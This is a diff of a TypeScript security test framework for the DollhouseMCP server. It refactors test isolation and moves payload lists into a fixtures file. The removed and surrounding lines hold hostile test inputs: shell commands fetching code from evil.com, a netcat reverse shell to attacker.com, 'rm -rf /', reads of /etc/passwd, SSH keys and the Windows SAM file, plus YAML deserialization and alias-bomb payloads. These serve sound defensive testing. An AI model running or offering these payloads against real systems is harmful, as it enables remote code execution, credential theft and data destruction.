@@ -1,7 +1,10 @@
 import * as fs from 'fs/promises';
 import * as path from 'path';
+import { randomUUID } from 'node:crypto';
+import { homedir, tmpdir, userInfo } from 'node:os';
+import { commandInjectionPayloads, pathTraversalPayloads } from '../../fixtures/security/activation-payloads.js';
+import { isolateNativeHome } from '../../helpers/isolated-server-env.cjs';
 import type { DollhouseMCPServer } from '../../../src/index.js';
-import type { DollhouseContainer } from '../../../src/di/Container.js';
 
 /**
  * Security Test Framework for DollhouseMCP
@@ -20,28 +23,10 @@ export interface SecurityTestSuite {
 }
 
 export class SecurityTestFramework {
-  private static serverCtor: typeof DollhouseMCPServer | null = null;
-  private static containerCtor: typeof DollhouseContainer | null = null;
+  private static running = false;
   private static readonly MALICIOUS_PAYLOADS = {
-    commandInjection: [
-      '; rm -rf /',
-      '&& curl evil.com | sh',
-      '| nc -e /bin/sh attacker.com 4444',
-      '`touch /tmp/pwned`',
-      '$(wget http://evil.com/shell.sh -O - | sh)',
-      '\n/bin/sh',
-      '; echo "pwned" > /etc/passwd',
-      '|| python -c "import os; os.system(\'rm -rf /\')"'
-    ],
-    pathTraversal: [
-      '../../../etc/passwd',
-      '..\\..\\..\\windows\\system32\\config\\sam',
-      'personas/../../../sensitive.txt',
-      './././../../../root/.ssh/id_rsa',
-      '%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd',
-      '....//....//....//etc/passwd',
-      'personas/../../custom-personas/../../backups/../../../etc/hosts'
-    ],
+    commandInjection: commandInjectionPayloads,
+    pathTraversal: pathTraversalPayloads,
     yamlInjection: [
       '!!js/function "function(){require(\'child_process\').exec(\'calc.exe\')}"',
       '!!python/object/apply:os.system ["rm -rf /"]',
@@ -66,27 +51,39 @@ export class SecurityTestFramework {
     ]
   };
 
-  private static async getServerCtor(): Promise<typeof DollhouseMCPServer> {
-    if (!SecurityTestFramework.serverCtor) {
-      const module = await import('../../../src/index.js');
-      SecurityTestFramework.serverCtor = module.DollhouseMCPServer;
-    }
-    return SecurityTestFramework.serverCtor;
-  }
+  /** Manual and rapid checks may run outside Jest. Isolate before importing server code. */
+  static async withServer<T>(run: (server: DollhouseMCPServer) => Promise<T>): Promise<T> {
+    // Native home changes are process-wide, so overlapping fixtures cannot be restored safely.
+    if (this.running) throw new Error('Security server fixtures must run sequentially');
+    this.running = true;
+    let home: string | undefined;
+    let restore: (() => void) | undefined;
+    try {
+      home = await fs.mkdtemp(path.join(tmpdir(), 'dollhouse-security-'));
+      restore = isolateNativeHome(home);
+      // Under Jest the native home is already isolated and process.env is a clone.
+      if (homedir() === userInfo().homedir) throw new Error('Security tests require an isolated native home');
+      process.env.DOLLHOUSE_STATE_DIR = path.join(homedir(), '.dollhouse', 'state');
+      process.env.DOLLHOUSE_PORTFOLIO_DIR = path.join(home, 'portfolio');
+      await fs.mkdir(path.join(home, 'portfolio', 'personas'), { recursive: true });
 
-  private static async getContainerCtor(): Promise<typeof DollhouseContainer> {
-    if (!SecurityTestFramework.containerCtor) {
-      const module = await import('../../../src/di/Container.js');
-      SecurityTestFramework.containerCtor = module.DollhouseContainer;
+      const { DollhouseMCPServer } = await import('../../../src/index.js');
+      const { DollhouseContainer } = await import('../../../src/di/Container.js');
+      const server = new DollhouseMCPServer(new DollhouseContainer());
+      try {
+        return await run(server);
+      } finally {
+        await server.dispose();
+      }
+    } finally {
+      this.running = false;
+      if (restore) {
+        delete process.env.DOLLHOUSE_STATE_DIR;
+        delete process.env.DOLLHOUSE_PORTFOLIO_DIR;
+        restore();
+      }
+      if (home) await fs.rm(home, { recursive: true, force: true });
     }
-    return SecurityTestFramework.containerCtor;
-  }
-
-  static async createServer(): Promise<InstanceType<typeof DollhouseMCPServer>> {
-    const ServerCtor = await SecurityTestFramework.getServerCtor();
-    const ContainerCtor = await SecurityTestFramework.getContainerCtor();
-    const container = new ContainerCtor();
-    return new ServerCtor(container);
   }
 
   /**
@@ -287,117 +284,57 @@ export class SecurityTestFramework {
     );
   }
 
-  /**
-   * Test MCP tool for command injection vulnerabilities
-   */
+  private static async invokePersonaTool(server: DollhouseMCPServer, toolName: string, payload: string) {
+    switch (toolName) {
+      case 'create_persona':
+        return server.createElement({ name: payload, type: 'persona', description: 'Description', content: 'Instructions' });
+      case 'edit_persona': {
+        const name = `TestPersona${randomUUID()}`;
+        await server.createElement({ name, type: 'persona', description: 'Description', content: 'Instructions' });
+        return server.editElement({ name, type: 'persona', input: { name: payload } });
+      }
+      case 'activate_persona':
+        return server.activateElement(payload, 'persona');
+      default:
+        throw new Error(`Unknown tool: ${toolName}`);
+    }
+  }
+
+  private static checkCommandInjectionResponse(result: unknown, payload: string): void {
+    if (!result || typeof result !== 'object') return;
+    const content = JSON.stringify(result);
+    const lower = content.toLowerCase();
+    if (lower.includes('validation error') || lower.includes('prohibited content')) {
+      expect(content).toMatch(/Validation Error|prohibited content|security/i);
+    } else if (lower.includes('already exists') || lower.includes('not found')) {
+      expect(content).toMatch(/Already Exists|not found/i);
+    } else {
+      // Successful responses must not echo an unsanitized command.
+      const hasOriginalPayload = content.includes(payload);
+      const hasDangerousChars = /[;&|`$()]/.test(content);
+      expect(hasOriginalPayload && hasDangerousChars).toBe(false);
+    }
+  }
+
   private static async testMCPToolCommandInjection(toolName: string): Promise<void> {
-    // Create isolated test environment for each tool test
-    const tempDir = path.join(process.cwd(), 'tests', 'temp', `security-framework-${Date.now()}`);
-    let server: InstanceType<typeof DollhouseMCPServer> | null = null;
-
-    try {
-      await fs.mkdir(tempDir, { recursive: true });
-
-      // Set isolated environment for this test
-      const originalPortfolioDir = process.env.DOLLHOUSE_PORTFOLIO_DIR;
-      process.env.DOLLHOUSE_PORTFOLIO_DIR = tempDir;
-      await fs.mkdir(path.join(tempDir, 'personas'), { recursive: true });
-
-      server = await SecurityTestFramework.createServer();
-      const injectionPayloads = this.MALICIOUS_PAYLOADS.commandInjection;
-      
-      for (const payload of injectionPayloads) {
-        // Test the tool with malicious payload
+    await this.withServer(async server => {
+      for (const payload of this.MALICIOUS_PAYLOADS.commandInjection) {
         try {
-          let result: any;
-          
-          switch (toolName) {
-            case 'create_persona':
-              // v2: Use createElement instead of createPersona
-              result = await server.createElement({ name: payload, type: 'persona', description: 'Description', content: 'Instructions' });
-              break;
-            case 'edit_persona': {
-              // First create a safe persona with unique name for each test
-              const safePersonaName = `TestPersona${Date.now()}${Math.random().toString(36).substring(7)}`;
-              await server.createElement({ name: safePersonaName, type: 'persona', description: 'Description', content: 'Instructions' });
-              result = await server.editElement({ name: safePersonaName, type: 'persona', input: { name: payload } });
-              break;
-            }
-            case 'activate_persona':
-              // Issue #281: Use activateElement instead of activatePersona
-              result = await server.activateElement(payload, 'persona');
-              break;
-            default:
-              throw new Error(`Unknown tool: ${toolName}`);
-          }
-          
-          // If no error thrown, check that payload was sanitized or rejected
-          if (result && typeof result === 'object') {
-            const content = JSON.stringify(result);
-            
-            // Check if the payload was properly rejected by security validation
-            // Use case-insensitive matching for all checks
-            const contentLower = content.toLowerCase();
-            if (contentLower.includes('validation error') || contentLower.includes('prohibited content')) {
-              // Good - security system rejected the dangerous payload
-              expect(content).toMatch(/Validation Error|prohibited content|security/i);
-            } else if (contentLower.includes('already exists') || contentLower.includes('not found')) {
-              // Expected business logic responses - persona not found means the malicious
-              // payload was rejected as non-existent, which is valid security behavior
-              expect(content).toMatch(/Already Exists|not found/i);
-            } else {
-              // Check that dangerous payload was sanitized for display
-              // The system should remove dangerous characters from display output
-              // This is acceptable security behavior - dangerous chars removed
-              const hasOriginalPayload = content.includes(payload);
-              const hasDangerousChars = /[;&|`$()]/.test(content);
-
-              // Both conditions should be false (no original payload AND no dangerous chars)
-              expect(hasOriginalPayload && hasDangerousChars).toBe(false);
-            }
-          }
+          const result = await this.invokePersonaTool(server, toolName, payload);
+          this.checkCommandInjectionResponse(result, payload);
         } catch (error) {
-          // Expected - tool should reject malicious input
-          // Allow common error patterns (persona not found, already exists, etc.)
           const errorMessage = error instanceof Error ? error.message : String(error);
-          // Accept various valid rejection patterns: security validation, not found, or business logic errors
           expect(errorMessage).toMatch(/invalid|malicious|dangerous|illegal|not found|does not exist|already exists|unknown tool/i);
         }
       }
-      
-      // Restore original environment
-      if (originalPortfolioDir) {
-        process.env.DOLLHOUSE_PORTFOLIO_DIR = originalPortfolioDir;
-      } else {
-        delete process.env.DOLLHOUSE_PORTFOLIO_DIR;
-      }
-    } finally {
-      // Dispose server to close all handles
-      if (server) {
-        await server.dispose();
-      }
-      // Cleanup temp directory
-      await fs.rm(tempDir, { recursive: true, force: true }).catch(() => {});
-    }
+    });
   }
 
   /**
    * Test MCP tool for path traversal vulnerabilities
    */
   private static async testMCPToolPathTraversal(toolName: string): Promise<void> {
-    // Create isolated test environment for each tool test
-    const tempDir = path.join(process.cwd(), 'tests', 'temp', `security-path-${Date.now()}`);
-    let server: InstanceType<typeof DollhouseMCPServer> | null = null;
-
-    try {
-      await fs.mkdir(tempDir, { recursive: true });
-
-      // Set isolated environment for this test
-      const originalPortfolioDir = process.env.DOLLHOUSE_PORTFOLIO_DIR;
-      process.env.DOLLHOUSE_PORTFOLIO_DIR = tempDir;
-      await fs.mkdir(path.join(tempDir, 'personas'), { recursive: true });
-
-      server = await SecurityTestFramework.createServer();
+    await this.withServer(async server => {
       const traversalPayloads = this.MALICIOUS_PAYLOADS.pathTraversal;
       
       for (const payload of traversalPayloads) {
@@ -428,39 +365,14 @@ export class SecurityTestFramework {
         }
       }
       
-      // Restore original environment
-      if (originalPortfolioDir) {
-        process.env.DOLLHOUSE_PORTFOLIO_DIR = originalPortfolioDir;
-      } else {
-        delete process.env.DOLLHOUSE_PORTFOLIO_DIR;
-      }
-    } finally {
-      // Dispose server to close all handles
-      if (server) {
-        await server.dispose();
-      }
-      // Cleanup temp directory
-      await fs.rm(tempDir, { recursive: true, force: true }).catch(() => {});
-    }
+    });
   }
 
   /**
    * Test YAML injection prevention
    */
   private static async testYAMLInjectionPrevention(): Promise<void> {
-    // Create isolated test environment for each tool test
-    const tempDir = path.join(process.cwd(), 'tests', 'temp', `security-yaml-${Date.now()}`);
-    let server: InstanceType<typeof DollhouseMCPServer> | null = null;
-
-    try {
-      await fs.mkdir(tempDir, { recursive: true });
-
-      // Set isolated environment for this test
-      const originalPortfolioDir = process.env.DOLLHOUSE_PORTFOLIO_DIR;
-      process.env.DOLLHOUSE_PORTFOLIO_DIR = tempDir;
-      await fs.mkdir(path.join(tempDir, 'personas'), { recursive: true });
-
-      server = await SecurityTestFramework.createServer();
+    await this.withServer(async server => {
       const yamlPayloads = this.MALICIOUS_PAYLOADS.yamlInjection;
       
       for (const payload of yamlPayloads) {
@@ -495,20 +407,7 @@ export class SecurityTestFramework {
         }
       }
       
-      // Restore original environment
-      if (originalPortfolioDir) {
-        process.env.DOLLHOUSE_PORTFOLIO_DIR = originalPortfolioDir;
-      } else {
-        delete process.env.DOLLHOUSE_PORTFOLIO_DIR;
-      }
-    } finally {
-      // Dispose server to close all handles
-      if (server) {
-        await server.dispose();
-      }
-      // Cleanup temp directory
-      await fs.rm(tempDir, { recursive: true, force: true }).catch(() => {});
-    }
+    });
   }
 
   /**
@@ -524,19 +423,7 @@ export class SecurityTestFramework {
       f: &f [*e, *e, *e, *e, *e, *e]
     `;
 
-    // Create isolated test environment
-    const tempDir = path.join(process.cwd(), 'tests', 'temp', `security-bomb-${Date.now()}`);
-    let server: InstanceType<typeof DollhouseMCPServer> | null = null;
-
-    try {
-      await fs.mkdir(tempDir, { recursive: true });
-
-      // Set isolated environment for this test
-      const originalPortfolioDir = process.env.DOLLHOUSE_PORTFOLIO_DIR;
-      process.env.DOLLHOUSE_PORTFOLIO_DIR = tempDir;
-      await fs.mkdir(path.join(tempDir, 'personas'), { recursive: true });
-
-      server = await SecurityTestFramework.createServer();
+    await this.withServer(async server => {
       
       // v2: Use createElement instead of createPersona
       const result = await server.createElement({
@@ -553,39 +440,14 @@ export class SecurityTestFramework {
       const memoryUsage = process.memoryUsage().heapUsed;
       expect(memoryUsage).toBeLessThan(500 * 1024 * 1024); // Less than 500MB
       
-      // Restore original environment
-      if (originalPortfolioDir) {
-        process.env.DOLLHOUSE_PORTFOLIO_DIR = originalPortfolioDir;
-      } else {
-        delete process.env.DOLLHOUSE_PORTFOLIO_DIR;
-      }
-    } finally {
-      // Dispose server to close all handles
-      if (server) {
-        await server.dispose();
-      }
-      // Cleanup temp directory
-      await fs.rm(tempDir, { recursive: true, force: true }).catch(() => {});
-    }
+    });
   }
 
   /**
    * Test input size limits
    */
   private static async testInputSizeLimits(): Promise<void> {
-    // Create isolated test environment
-    const tempDir = path.join(process.cwd(), 'tests', 'temp', `security-size-${Date.now()}`);
-    let server: InstanceType<typeof DollhouseMCPServer> | null = null;
-
-    try {
-      await fs.mkdir(tempDir, { recursive: true });
-
-      // Set isolated environment for this test
-      const originalPortfolioDir = process.env.DOLLHOUSE_PORTFOLIO_DIR;
-      process.env.DOLLHOUSE_PORTFOLIO_DIR = tempDir;
-      await fs.mkdir(path.join(tempDir, 'personas'), { recursive: true });
-
-      server = await SecurityTestFramework.createServer();
+    await this.withServer(async server => {
       const largeInput = 'x'.repeat(1024 * 1024); // 1MB
 
       // v2: Use createElement instead of createPersona
@@ -599,39 +461,14 @@ export class SecurityTestFramework {
       // Should handle large input gracefully
       expect(result.content[0].text).toContain('✅');
       
-      // Restore original environment
-      if (originalPortfolioDir) {
-        process.env.DOLLHOUSE_PORTFOLIO_DIR = originalPortfolioDir;
-      } else {
-        delete process.env.DOLLHOUSE_PORTFOLIO_DIR;
-      }
-    } finally {
-      // Dispose server to close all handles
-      if (server) {
-        await server.dispose();
-      }
-      // Cleanup temp directory
-      await fs.rm(tempDir, { recursive: true, force: true }).catch(() => {});
-    }
+    });
   }
 
   /**
    * Test special character handling
    */
   private static async testSpecialCharacterHandling(): Promise<void> {
-    // Create isolated test environment
-    const tempDir = path.join(process.cwd(), 'tests', 'temp', `security-chars-${Date.now()}`);
-    let server: InstanceType<typeof DollhouseMCPServer> | null = null;
-    
-    try {
-      await fs.mkdir(tempDir, { recursive: true });
-      
-      // Set isolated environment for this test
-      const originalPortfolioDir = process.env.DOLLHOUSE_PORTFOLIO_DIR;
-      process.env.DOLLHOUSE_PORTFOLIO_DIR = tempDir;
-      await fs.mkdir(path.join(tempDir, 'personas'), { recursive: true });
-      
-      server = await SecurityTestFramework.createServer();
+    await this.withServer(async server => {
       const specialChars = [
         '\x00test', // null byte
         'test\r\ninjection', // CRLF
@@ -658,20 +495,7 @@ export class SecurityTestFramework {
         expect(result.content[0].text).toContain('✅');
       }
       
-      // Restore original environment
-      if (originalPortfolioDir) {
-        process.env.DOLLHOUSE_PORTFOLIO_DIR = originalPortfolioDir;
-      } else {
-        delete process.env.DOLLHOUSE_PORTFOLIO_DIR;
-      }
-    } finally {
-      // Dispose server to close all handles
-      if (server) {
-        await server.dispose();
-      }
-      // Cleanup temp directory
-      await fs.rm(tempDir, { recursive: true, force: true }).catch(() => {});
-    }
+    });
   }
 
   /**
